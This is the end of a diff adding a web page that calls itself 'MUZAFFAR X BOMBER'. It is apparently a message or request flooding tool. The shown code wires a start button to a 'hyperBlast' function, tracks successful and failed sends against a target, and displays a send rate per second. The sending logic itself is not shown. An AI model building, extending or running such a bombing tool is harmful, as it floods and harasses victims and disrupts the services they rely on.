+  state.renderTimer = setInterval(() => {
+    statMessages.textContent = success.toLocaleString('en-IN');
+    qFailStat.textContent = failed.toLocaleString('en-IN');
+    const pct = Math.min(100, (success / target) * 100);
+    progressBar.style.width = pct.toFixed(2) + '%';
+    progressPct.textContent = pct.toFixed(0) + '%';
+    flushLogs();
+  }, RENDER_INTERVAL);
+
+  let lastSent = 0, lastTime = Date.now();
+  state.speedTimer = setInterval(() => {
+    const now = Date.now(), dt = (now - lastTime) / 1000;
+    if(dt > 0){
+      const speed = Math.round((success - lastSent) / dt);
+      qSpeedStat.textContent = speed.toLocaleString('en-IN') + '/s';
+    }
+    lastSent = success; lastTime = now;
+  }, 500);
+
+  pump();
+}
+
+startBtn.addEventListener('click', hyperBlast);
+stopBtn.addEventListener('click', () => {
+  state.stopFlag = true;
+  toast('⏹ Stopping…');
+  log('⏹ Stop requested', 'warn');
+});
+
+log('💣 MUZAFFAR X BOMBER initialized', 'info');
+flushLogs();
+
+state.loadPromise = loadAllDevicesInBackground();
+</script>
+</body>
+</html>
